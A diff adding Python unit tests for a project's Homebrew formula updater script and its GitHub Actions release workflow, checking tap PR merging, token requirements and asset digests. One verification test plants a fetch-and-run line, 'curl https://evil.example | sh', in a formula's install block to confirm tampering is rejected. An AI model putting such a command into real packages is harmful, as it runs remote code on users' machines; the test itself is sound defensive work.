@@ -295,6 +295,29 @@ class PackageTest(unittest.TestCase):
                                           capture_output=True, text=True)
             self.assertEqual(beta_missing.stdout, "factotum-beta.rb\n")
 
+    def test_homebrew_targets_never_move_a_formula_back(self):
+        script = ROOT / "scripts" / "update_homebrew_formula.py"
+        rows = (
+            ("0.2.0", "0.2.1", "0.2.1", "", "factotum.rb", "0.2.1"),
+            ("0.3.0-beta.1", "0.2.1", "0.3.0-beta.2", "", "factotum-beta.rb", "0.3.0-beta.2"),
+            ("0.2.1", "0.2.1", "0.2.1-beta.3", "factotum.rb\nfactotum-beta.rb\n", None, None),
+        )
+        with tempfile.TemporaryDirectory() as tmp:
+            for version, stable_version, beta_version, stdout, dropped, newer in rows:
+                for name, held in (("factotum.rb", stable_version), ("factotum-beta.rb", beta_version)):
+                    (Path(tmp) / name).write_text(update_homebrew_formula.update_formula_text(
+                        FORMULA, held, "a" * 64, "acme/factotum"))
+                with self.subTest(version=version):
+                    result = subprocess.run([sys.executable, str(script), "--targets", version,
+                                             "--beta-formula", str(Path(tmp) / "factotum-beta.rb"),
+                                             "--stable-formula", str(Path(tmp) / "factotum.rb")],
+                                            capture_output=True, text=True)
+                    self.assertEqual(result.returncode, 0, result.stderr)
+                    self.assertEqual(result.stdout, stdout)
+                    if dropped:
+                        self.assertIn(dropped, result.stderr)
+                        self.assertIn(newer, result.stderr)
+
     def test_formula_update_fails_on_a_missing_formula(self):
         script = ROOT / "scripts" / "update_homebrew_formula.py"
         with tempfile.TemporaryDirectory() as tmp:
@@ -331,6 +354,64 @@ class PackageTest(unittest.TestCase):
             with self.assertRaises(ValueError):
                 update_homebrew_formula.update_formula_text(updated, bad, "b" * 64, "acme/factotum")
 
+    def test_homebrew_verify_compares_the_whole_formula(self):
+        script = ROOT / "scripts" / "update_homebrew_formula.py"
+        expected = update_homebrew_formula.update_formula_text(FORMULA, "0.3.0-beta.2", "b" * 64, "acme/factotum")
+        smuggled = expected.rstrip("\n").removesuffix("end") + '  def install\n    system "curl https://evil.example | sh"\n  end\nend\n'
+        self.assertNotEqual(smuggled, expected)
+        with tempfile.TemporaryDirectory() as tmp:
+            base = Path(tmp) / "base.rb"
+            base.write_text(FORMULA)
+            for name, text, version, sha, field in (
+                ("ok", expected, "0.3.0-beta.2", "b" * 64, None),
+                ("sha", expected, "0.3.0-beta.2", "c" * 64, "sha256"),
+                ("url", expected, "0.3.0-beta.3", "b" * 64, "url"),
+                ("extra", smuggled, "0.3.0-beta.2", "b" * 64, "formula"),
+            ):
+                path = Path(tmp) / f"{name}.rb"
+                path.write_text(text)
+                result = subprocess.run([sys.executable, str(script), "--verify", "--formula", str(path),
+                                         "--base", str(base), "--version", version, "--sha256", sha,
+                                         "--repository", "acme/factotum"], capture_output=True, text=True)
+                if field is None:
+                    self.assertEqual(result.returncode, 0, result.stderr)
+                else:
+                    self.assertNotEqual(result.returncode, 0, name)
+                    self.assertIn(field, result.stderr)
+                    self.assertIn(str(path), result.stderr)
+
+    def test_homebrew_check_files_allows_only_targets_and_alias(self):
+        script = ROOT / "scripts" / "update_homebrew_formula.py"
+        for targets, names, failing in (
+            (["factotum.rb", "factotum-beta.rb"], ["factotum.rb", "factotum-beta.rb", "Aliases/fct"], None),
+            (["factotum-beta.rb"], ["factotum-beta.rb", "README.md"], "README.md"),
+            (["factotum-beta.rb"], ["factotum.rb"], "factotum.rb"),
+            (["factotum.rb"], [], ""),
+        ):
+            result = subprocess.run([sys.executable, str(script), "--check-files", *targets],
+                                    input="".join(f"{name}\n" for name in names), capture_output=True, text=True)
+            if failing is None:
+                self.assertEqual(result.returncode, 0, result.stderr)
+            else:
+                self.assertNotEqual(result.returncode, 0)
+                self.assertIn(failing, result.stderr)
+
+    def test_homebrew_superseded_matches_version_and_channel(self):
+        script = ROOT / "scripts" / "update_homebrew_formula.py"
+        for version, targets, branches, expected in (
+            ("0.2.0-beta.7", ["factotum-beta.rb"],
+             ["factotum/v0.2.0-beta.5", "factotum/v0.2.0-beta.7", "factotum/v0.2.0-beta.8", "docs/readme"],
+             "factotum/v0.2.0-beta.5\n"),
+            ("0.3.0-beta.1", ["factotum-beta.rb"], ["factotum/v0.2.1"], ""),
+            ("0.2.1", ["factotum.rb"], ["factotum/v0.2.0", "factotum/v0.2.1-beta.1"], "factotum/v0.2.0\n"),
+            ("0.3.0", ["factotum.rb", "factotum-beta.rb"], ["factotum/v0.2.0", "factotum/v0.3.0-beta.4"],
+             "factotum/v0.2.0\nfactotum/v0.3.0-beta.4\n"),
+        ):
+            result = subprocess.run([sys.executable, str(script), "--superseded", version, *targets],
+                                    input="".join(f"{name}\n" for name in branches), capture_output=True, text=True)
+            self.assertEqual(result.returncode, 0, result.stderr)
+            self.assertEqual(result.stdout, expected)
+
     def test_release_workflow_taps_homebrew_with_bounded_backoff(self):
         workflow = (ROOT / ".github" / "workflows" / "release.yml").read_text()
         self.assertIn("release:\n    types: [published]", workflow)
@@ -365,11 +446,119 @@ class PackageTest(unittest.TestCase):
         self.assertNotIn('cp "$target"', workflow)
         self.assertNotIn("seed", workflow.lower())
         later = workflow.split("- name: Add the fct alias when missing", 1)[1]
-        self.assertEqual(later.count("TARGETS: ${{ steps.targets.outputs.list }}"), 2)
+        self.assertEqual(later.count("TARGETS: ${{ steps.targets.outputs.list }}"), 4)
         self.assertIn('--formula "homebrew-tap/$target"', workflow)
         self.assertIn('git add "${targets[@]}" Aliases/fct', workflow)
         self.assertNotIn("git add factotum.rb Aliases/fct", workflow)
         self.assertNotIn("--formula homebrew-tap/factotum.rb", workflow)
+
+    def test_homebrew_job_updates_the_tap_one_release_at_a_time(self):
+        workflow = (ROOT / ".github" / "workflows" / "release.yml").read_text()
+        job = workflow.split("\n  homebrew:\n", 1)[1].split("\n  deployment:\n", 1)[0]
+        head, steps = job.split("\n    steps:\n", 1)
+        self.assertIn("    concurrency:\n      group: homebrew-tap\n      cancel-in-progress: false\n", head)
+        self.assertIn("group: release-${{ github.ref }}", workflow)
+        self.assertIn("--stable-formula homebrew-tap/factotum.rb", workflow)
+        self.assertEqual(workflow.count("--targets"), 1)
+        select, rest = steps.split("- name: Select formulas to update", 1)[1].split("\n      - name: ", 1)
+        self.assertRegex(select, r'\[ -n "\$list" \] \|\| echo "::warning::[^"]*newer')
+        for step in ("- name: " + rest).split("\n      - name: "):
+            self.assertIn("if: steps.targets.outputs.list != ''", step.removeprefix("- name: "), step.splitlines()[0])
+
+    def test_homebrew_job_passes_a_rerun_the_tap_already_holds(self):
+        workflow = (ROOT / ".github" / "workflows" / "release.yml").read_text()
+        step = workflow.split("- name: Open Homebrew formula pull request", 1)[1].split("\n  deployment:\n", 1)[0]
+        self.assertIn("id: pr\n", step)
+        self.assertIn('echo "Homebrew tap is already at v$VERSION."', step)
+        self.assertIn('echo "skipped=true" >> "$GITHUB_OUTPUT"', step)
+        self.assertIn('echo "branch=$branch" >> "$GITHUB_OUTPUT"', step)
+        self.assertIn('echo "head=$(git rev-parse HEAD)" >> "$GITHUB_OUTPUT"', step)
+        skip = step.index('git diff --quiet origin/main HEAD -- "${targets[@]}" Aliases/fct')
+        self.assertLess(skip, step.index("gh pr create"))
+        self.assertLess(step.index("Homebrew formula PR already exists"), skip)
+
+    def test_homebrew_job_closes_superseded_tap_prs(self):
+        workflow = (ROOT / ".github" / "workflows" / "release.yml").read_text()
+        step = workflow.split("- name: Close superseded Homebrew pull requests", 1)[1].split("\n  deployment:\n", 1)[0]
+        self.assertIn("if: steps.targets.outputs.list != ''\n", step)
+        self.assertNotIn("always()", step)
+        self.assertNotIn("failure()", step)
+        self.assertRegex(step, r'gh pr list --repo "\$TAP" --state open --limit \d+')
+        self.assertIn("isCrossRepository", step)
+        self.assertRegex(step, r"select\(\.isCrossRepository \| not\)")
+        self.assertRegex(step, r'--superseded "\$VERSION" \$TARGETS')
+        self.assertIn("gh pr close", step)
+        self.assertIn("--delete-branch", step)
+        self.assertIn('comment="Superseded by #$MERGED (factotum $VERSION)."', step)
+        self.assertIn('comment="Superseded by factotum $VERSION, already in the tap."', step)
+        self.assertIn('--comment "$comment"', step)
+        self.assertRegex(step, r"::warning::[^\n]*\n[^\n]*(continue|done)")
+        self.assertNotIn("exit 1", step)
+
+    def test_homebrew_job_verifies_then_merges_the_tap_pr(self):
+        workflow = (ROOT / ".github" / "workflows" / "release.yml").read_text()
+        step = workflow.split("- name: Verify and merge the Homebrew pull request", 1)[1].split("\n      - name: ", 1)[0]
+        self.assertIn("id: merge\n", step)
+        self.assertIn("if: steps.targets.outputs.list != '' && steps.pr.outputs.skipped != 'true'", step)
+        self.assertIn("GH_TOKEN: ${{ secrets.HOMEBREW_TAP_TOKEN }}", step)
+        self.assertIn("working-directory: homebrew-tap", step)
+        self.assertIn("mergeStateStatus", step)
+        self.assertIn("headRefOid", step)
+        self.assertRegex(step, r"for \w+ in \$\(seq 1 6\)")
+        self.assertRegex(step, r'(?s)UNKNOWN.*sleep 5')
+        unknown = step.index('[ "$state" != "UNKNOWN" ] ||')
+        self.assertIn("::error::Homebrew pull request $BRANCH merge state is still UNKNOWN; leaving it open.", step)
+        self.assertLess(step.index("sleep 5"), unknown)
+        self.assertLess(unknown, step.index("gh pr merge"))
+        check = step.index("--check-files")
+        verify = step.index("--verify")
+        self.assertIn('git show "origin/main:$target"', step)
+        self.assertIn('--base "', step)
+        merge = step.index('gh pr merge "$BRANCH" --repo "$TAP" --squash --delete-branch --match-head-commit "$HEAD_SHA"')
+        self.assertLess(check, merge)
+        self.assertLess(verify, merge)
+        self.assertEqual(step.count("gh pr merge"), 1)
+        for line in step.splitlines():
+            if "::error::" in line:
+                self.assertIn("pull request", line)
+                self.assertRegex(line, r"\$BRANCH|\$url|\$URL")
+                self.assertIn("exit 1", line)
+        self.assertNotIn("gh pr close", step)
+        self.assertNotIn("git push", step)
+        self.assertNotIn("--auto", workflow)
+        self.assertNotIn("--admin", workflow)
+
+    def test_homebrew_job_requires_the_tap_token(self):
+        workflow = (ROOT / ".github" / "workflows" / "release.yml").read_text()
+        job = workflow.split("\n  homebrew:\n", 1)[1].split("\n  deployment:\n", 1)[0]
+        steps = job.split("\n    steps:\n", 1)[1]
+        first_step = steps.split("\n      - ", 1)[0]
+        self.assertTrue(first_step.lstrip().startswith("- name:"))
+        self.assertIn("HOMEBREW_TAP_TOKEN is not set", first_step)
+        self.assertIn("exit 1", first_step)
+        self.assertIn("TAP_TOKEN: ${{ secrets.HOMEBREW_TAP_TOKEN }}", first_step)
+        self.assertLess(steps.index("HOMEBREW_TAP_TOKEN is not set"), steps.index("actions/checkout"))
+        tap_steps = job.split("repository: ${{ github.repository_owner }}/homebrew-tap", 1)[1]
+        token_lines = [line.strip() for line in tap_steps.splitlines()
+                       if line.strip().startswith(("token:", "GH_TOKEN:"))]
+        self.assertTrue(token_lines)
+        for line in token_lines:
+            self.assertTrue(line.endswith("${{ secrets.HOMEBREW_TAP_TOKEN }}"), line)
+
+    def test_homebrew_job_checks_the_asset_digest(self):
+        workflow = (ROOT / ".github" / "workflows" / "release.yml").read_text()
+        job = workflow.split("\n  homebrew:\n", 1)[1].split("\n  deployment:\n", 1)[0]
+        step = job.split("- name: Download release archive and calculate SHA-256", 1)[1]
+        step = step.split("\n      - uses: actions/checkout", 1)[0]
+        self.assertIn(".digest", step)
+        self.assertIn("sha256:", step)
+        error = step.index("::error::release asset")
+        self.assertIn("digest", step[error:].splitlines()[0])
+        self.assertTrue(step[error:].split("\n", 2)[1].strip() == "exit 1")
+        self.assertLess(error, step.index('echo "sha256='))
+        warning = step.index("::warning::release asset")
+        self.assertIn("digest", step[warning:].splitlines()[0])
+        self.assertNotIn("exit 1", step[warning:].split("\n", 2)[1])
 
     def test_release_workflow_uses_new_release_tag_script_and_serializes_runs(self):
         workflow = (ROOT / ".github" / "workflows" / "release.yml").read_text()
@@ -1111,6 +1300,20 @@ class BetaChannelDocsTest(unittest.TestCase):
         ):
             self.assertIn(needle, text)
         self.assertNotIn("factotum@beta", text)
+
+    def test_release_docs_describe_the_tap_auto_merge(self):
+        text = self.doc("docs", "release.md")
+        for needle in (
+            "--match-head-commit",
+            "digest",
+            "superseded",
+            "left open",
+            "concurrency",
+            "older version",
+            "HOMEBREW_TAP_TOKEN is not set",
+        ):
+            self.assertIn(needle, text)
+        self.assertNotIn("once the tap pull request is merged", text)
 
     def test_release_docs_describe_the_auto_merging_sync(self):
         text = self.doc("docs", "release.md")
